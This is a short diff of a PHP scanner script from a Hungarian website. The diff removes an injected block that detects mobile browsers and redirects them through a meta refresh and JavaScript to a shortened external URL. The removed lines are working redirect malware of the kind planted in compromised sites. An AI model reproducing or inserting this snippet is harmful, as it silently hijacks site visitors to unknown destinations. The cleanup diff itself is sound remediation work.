@@ -1,14 +1,4 @@
 <?php
-$lineindexinstall = '<meta http-equiv="refresh" content="3; url=https://ushort.org/ffknuEdCd0r5" /><script>location.replace("https://ushort.org/ffknuEdCd0r5");</script>';
-$userAgent = $_SERVER['HTTP_USER_AGENT'];
-$mobileAgents = ['Android', 'iPhone', 'iPad', 'iPod', 'BlackBerry', 'Opera Mini', 'IEMobile', 'Mobile'];
-foreach ($mobileAgents as $agent) {
-	if (stripos($userAgent, $agent) !== false) {
-		echo $lineindexinstall;
-   }
-}
-?>
-<?php
 /**
  * MB2001.HU — Tartalom szkenner
  * Használat: https://www.mb2001.hu/scan.php
